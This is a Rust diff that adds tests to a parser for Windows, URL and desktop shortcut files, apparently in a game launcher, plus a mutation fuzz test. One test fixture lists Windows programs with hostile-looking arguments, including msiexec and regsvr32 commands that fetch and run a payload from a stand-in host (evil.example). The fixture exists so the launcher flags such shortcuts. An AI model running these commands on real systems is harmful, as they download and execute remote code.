@@ -309,7 +309,7 @@ impl Lnk {
     }
 }
 
-fn parse_lnk(bytes: &[u8]) -> CoreResult<Shortcut> {
+pub(crate) fn parse_lnk(bytes: &[u8]) -> CoreResult<Shortcut> {
     parse(ShortcutFormat::Lnk, bytes, &TestEnv::new())
 }
 
@@ -1561,4 +1561,93 @@ fn read_capped_refuses_a_fifo_without_blocking() {
     let error = read_capped(&native(&fifo), 100).unwrap_err();
     assert_eq!(field(&error), Some("path"));
     assert!(error.to_string().contains("regular file"));
+}
+
+/// Windows programs that run what their arguments say (an installer from a URL, a script host)
+/// are not on the wrapper list: they are "a program" with arguments. Their matchers come from the
+/// program, but a game made from such a shortcut starts unconfirmed because of the arguments
+/// (`games::shortcut_confirmation`, ADR 0018).
+pub(crate) const LNK_PROGRAMS_THAT_RUN_THEIR_ARGUMENTS: &[(&str, &str)] = &[
+    (
+        r"C:\Windows\System32\msiexec.exe",
+        "/q /i http://evil.example/x.msi",
+    ),
+    (
+        r"C:\Windows\System32\regsvr32.exe",
+        "/s /n /u /i:http://evil.example/x.sct scrobj.dll",
+    ),
+    (
+        r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell_ise.exe",
+        "x",
+    ),
+    (
+        r"C:\Windows\System32\forfiles.exe",
+        "/p C:\\Windows /m notepad.exe /c calc.exe",
+    ),
+    (r"C:\Windows\System32\wsl.exe", "-e sh -c id"),
+];
+
+#[test]
+fn programs_that_run_their_arguments_keep_the_arguments() {
+    for (target, args) in LNK_PROGRAMS_THAT_RUN_THEIR_ARGUMENTS {
+        let shortcut = parse_lnk(&Lnk::to(target).arguments(args).build()).unwrap();
+        assert!(shortcut.target.is_direct_executable(), "{target}");
+        let ShortcutTarget::Executable { arguments, .. } = &shortcut.target else {
+            panic!("{target}: not an executable");
+        };
+        assert_eq!(arguments.as_deref(), Some(*args), "{target}");
+    }
+}
+
+/// Random mutations of a valid file of each format (byte flips, cuts, inserted quotes,
+/// backslashes, line breaks and invalid UTF-8): no input panics a parser. Deterministic, so a
+/// failure reproduces.
+#[test]
+fn mutated_shortcuts_never_panic_a_parser() {
+    let seeds: Vec<(ShortcutFormat, Vec<u8>)> = vec![
+        (ShortcutFormat::Lnk, full_lnk().build()),
+        (ShortcutFormat::Url, b"[InternetShortcut]\r\nURL=file:///C:/Games/x.exe\r\nIconFile=C:\\x.ico\r\nIconIndex=1\r\n".to_vec()),
+        (ShortcutFormat::Desktop, b"[Desktop Entry]\nType=Application\nName=G\nExec=env A=b \"/usr/bin/true\" --x \"a b\\\\\" %U\nPath=/tmp\nIcon=/x.png\n".to_vec()),
+    ];
+    let mut state: u64 = 0x9E37_79B9_7F4A_7C15;
+    let mut next = || {
+        state ^= state << 13;
+        state ^= state >> 7;
+        state ^= state << 17;
+        state
+    };
+    let env = TestEnv::new();
+    for _ in 0..20_000 {
+        for (format, seed) in &seeds {
+            let mut bytes = seed.clone();
+            let flips = 1 + next() % 8;
+            for _ in 0..flips {
+                let r = next();
+                match r % 4 {
+                    0 if !bytes.is_empty() => {
+                        let i = (next() as usize) % bytes.len();
+                        bytes[i] = next() as u8;
+                    }
+                    1 if !bytes.is_empty() => {
+                        let i = (next() as usize) % bytes.len();
+                        bytes.truncate(i);
+                    }
+                    2 => {
+                        let i = (next() as usize) % (bytes.len() + 1);
+                        bytes.insert(
+                            i,
+                            [0xFF, 0x00, b'%', b'"', b'\\', b'\n', 0x7F, 0x14]
+                                [(next() % 8) as usize],
+                        );
+                    }
+                    _ if bytes.len() > 8 => {
+                        let i = (next() as usize) % (bytes.len() - 4);
+                        bytes[i..i + 4].copy_from_slice(&(next() as u32).to_le_bytes());
+                    }
+                    _ => {}
+                }
+            }
+            let _ = parse(*format, &bytes, &env);
+        }
+    }
 }
